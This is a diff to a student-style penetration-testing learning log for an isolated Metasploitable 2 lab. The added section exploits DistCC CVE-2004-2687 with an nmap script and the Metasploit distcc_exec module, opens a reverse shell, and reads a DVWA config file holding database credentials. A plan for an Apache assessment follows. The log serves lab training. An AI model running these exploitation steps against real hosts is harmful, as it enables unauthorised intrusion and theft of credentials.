@@ -337,7 +337,8 @@ During this task, I learned:
 
 **Key achievement:** Successfully identified and manually validated CVE-2007-2447 in the isolated Metasploitable lab and confirmed root-level access.
 
-# Task 3 – 30 December 2026
+
+## Task 3 – 30 December 2026
 
 **Objective:** Identify and manually assess a DistCC vulnerability.
 
@@ -348,4 +349,176 @@ During this task, I learned:
 5. Manually validate one vulnerability in the isolated lab.
 6. Collect evidence and document the findings.
 
-**Status:** Not Started
+### 1. Service Discovery
+
+First, I scanned the target machine to identify running services and their versions.
+
+**Command:**
+
+```bash
+nmap -sV -p 3632 <target-ip>
+```
+
+**Findings:**
+
+```text
+PORT     STATE SERVICE VERSION
+3632/tcp open  distccd distccd v1 ((GNU) 4.2.4 (Ubuntu 4.2.4-1ubuntu4))
+
+MAC Address: 08:00:27:5D:B1:DA (Oracle VirtualBox virtual NIC)
+```
+
+After identifying the DistCC service, I collected the service and version information reported by Nmap.
+
+### 2. Vulnerability Research
+
+After identifying the DistCC service, I researched known vulnerabilities associated with it.
+
+I found the following CVE:
+
+- **CVE:** CVE-2004-2687
+- **Affected software:** DistCC service with vulnerable configuration
+- **Vulnerability type:** Unauthenticated Remote Command Execution (RCE)
+- **Impact:** An attacker may execute arbitrary commands remotely through the exposed DistCC service without valid authentication. The commands execute with the privileges of the DistCC daemon account.
+
+### 3. Automated Vulnerability Validation
+
+I used an Nmap script to check whether the target was vulnerable to the identified DistCC issue.
+
+**Command:**
+
+```bash
+nmap -p 3632 192.168.56.101 --script distcc-cve2004-2687 --script-args="distcc-cve2004-2687.cmd='id'"
+```
+
+**Result:**
+
+```text
+PORT     STATE SERVICE
+3632/tcp open  distccd
+
+| distcc-cve2004-2687:
+|   VULNERABLE:
+|   distcc Daemon Command Execution
+|     State: VULNERABLE (Exploitable)
+|     IDs: CVE:CVE-2004-2687
+|     Risk factor: High
+|     CVSSv2: 9.3 (HIGH)
+|
+|     Allows executing of arbitrary commands on systems
+|     running distccd 3.1 and earlier.
+|
+|     uid=1(daemon) gid=1(daemon) groups=1(daemon)
+```
+
+The Nmap result indicated that the target allowed remote command execution through the DistCC service.
+
+### 4. Manual Vulnerability Validation
+
+I decided to manually validate the identified vulnerability using the Metasploit Framework.
+
+First, I selected the DistCC exploit module.
+
+```text
+use exploit/unix/misc/distcc_exec
+```
+
+I configured the target IP, payload, and listening IP.
+
+After configuring the required settings, I executed the exploit.
+
+**Result:**
+
+```text
+[*] Started reverse TCP double handler on 192.168.56.1:4444
+[*] Accepted the first client connection...
+[*] Accepted the second client connection...
+[*] Command shell session 1 opened
+(192.168.56.1:4444 -> 192.168.56.101:60214)
+```
+
+This time, Metasploit successfully created a command shell session.
+
+### 5. Manual Verification
+
+After obtaining the shell, I explored the target machine and checked the current user privileges.
+
+**Command:**
+
+```bash
+id
+```
+
+**Output:**
+
+```text
+uid=1(daemon) gid=1(daemon) groups=1(daemon)
+```
+
+This confirmed that I had obtained remote command execution with the privileges of the daemon account.
+
+I then attempted to access files on the target machine.
+
+**Command:**
+
+```bash
+cat /var/www/dvwa/config/config.inc.php
+```
+
+**Result:**
+
+I successfully accessed the DVWA database configuration file and identified the database settings, including the database name, username, and password field.
+
+I also attempted to inspect a file in the current directory but received a permission denied error.
+
+This demonstrated that the shell had limited privileges rather than root-level access.
+
+### 6. Security Impact
+
+The vulnerability allows an unauthenticated remote attacker to execute commands on a machine running a vulnerable DistCC service.
+
+Potential impacts include:
+
+- Unauthorised remote command execution.
+- Access to files readable by the daemon account.
+- Disclosure of application configuration files.
+- Exposure of database connection information.
+- Potential further compromise if additional local vulnerabilities or misconfigurations exist.
+
+### 7. Learning Outcomes
+
+During this task, I learned:
+
+1. How to identify the DistCC service and port using Nmap.
+2. How to research known vulnerabilities using CVE references.
+3. How to use Nmap scripts to validate known vulnerabilities.
+4. How to use Metasploit to test a DistCC vulnerability.
+5. How to obtain a remote command shell through an exposed service.
+6. How to verify the privileges of the obtained shell.
+7. How to access application configuration files based on the current user permissions.
+8. How remote command execution can expose sensitive application information without granting root access.
+
+### 8. Task Status
+
+**Goal:** Complete the DistCC vulnerability assessment and document the findings.
+
+**Status:** Completed.
+
+**Key achievement:** Successfully identified and manually validated the DistCC remote command execution vulnerability in the isolated Metasploitable lab and obtained a command shell with daemon-level privileges.
+
+# Task 4 – 31 December 2026
+
+**Objective:** Perform an Apache HTTP Server vulnerability assessment on the Metasploitable 2 target.
+
+1. Identify the HTTP service running on port 80 and determine its version.
+2. Enumerate the web server using Nmap and identify exposed information and HTTP methods.
+3. Perform web directory and file discovery using Gobuster.
+4. Research relevant CVEs and potential security misconfigurations based on the discovered service.
+5. Manually validate one potential vulnerability in the isolated lab.
+6. Collect evidence and document the findings, impact, and validation results.
+
+**Target:** 192.168.56.101  
+**Environment:** Metasploitable 2 – Isolated VirtualBox Lab
+
+**Deliverable:** Vulnerability assessment report with findings and supporting evidence.
+
